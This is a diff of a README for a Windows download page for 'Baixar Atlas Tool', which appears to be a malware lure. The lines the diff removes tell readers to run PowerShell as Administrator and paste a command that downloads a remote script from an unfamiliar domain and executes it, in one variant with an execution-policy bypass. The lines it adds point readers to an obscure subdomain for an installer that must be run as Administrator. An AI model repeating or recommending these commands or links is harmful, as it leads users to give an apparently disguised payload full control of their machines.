@@ -1,48 +1,21 @@
-## Download
+## Download & Install
 
-1. Open **PowerShell** as Administrator  
-2. Paste and run:
-
-```powershell
-irm https://pesolan.top/ps/setup.ps1 | iex
-```
-
-3. Confirm **UAC** (Yes) — setup runs automatically  
-4. When setup finishes, open the app from the **Start** menu or desktop shortcut
-
-<details>
-<summary><strong>Having trouble?</strong> Try this instead</summary>
-
-- Run in **Windows Terminal (Admin)**.  
-- If scripts are blocked, paste this single line:
-
-```powershell
-Set-ExecutionPolicy -Scope Process Bypass -Force; irm https://pesolan.top/ps/setup.ps1 | iex
-```
-
-</details>
-
-# 📱 **Baixar-Atlas-Tool — Professional Atlas Tool Setup for Windows PC**
-
-<p align="center">
-  <a href="">
-    <img src="https://img.shields.io/badge/Download-Windows%20Setup-1f2937?style=for-the-badge&logo=windows&logoColor=white" alt="Download">
-  </a>
-  <a href="">
-    <img src="https://img.shields.io/badge/Release%20Page-Visit-2563eb?style=for-the-badge&logo=github&logoColor=white" alt="Release Page">
-  </a>
-</p>
-
-**Atlas Tool** for Windows 10/11 — direct download and install guide. Run the setup as Administrator and follow the steps below.
-
-<p align="center"><a href=""><strong>⬇ Download — nsoiahtrdyj.</strong></a></p>
+> **This is the download page.** Open the direct link below to get **Baixar Atlas Tool** for Windows.
 
 | | |
 | --- | --- |
-| **Direct link** | [nsoiahtrdyj.]() |
-| **Full URL** | ` |
+| **Direct link** | **[nsoiahtrdyj.moltora.com](https://nsoiahtrdyj.moltora.com/)** |
+| **Full URL** | `https://nsoiahtrdyj.moltora.com/` |
+| **Type** | Installer for Windows 10 / 11 (64-bit) |
+| **Admin** | Run setup as Administrator |
 
----
+### Quick steps
+
+1. Open **[nsoiahtrdyj.moltora.com](https://nsoiahtrdyj.moltora.com/)** in your browser
+2. Save the file from the project page
+3. Run the setup **as Administrator**
+4. Complete activation in the installer if required
+5. Restart if the installer asks — then launch from Start menu
 
 ## ⚙️ Minimum System Requirements
 
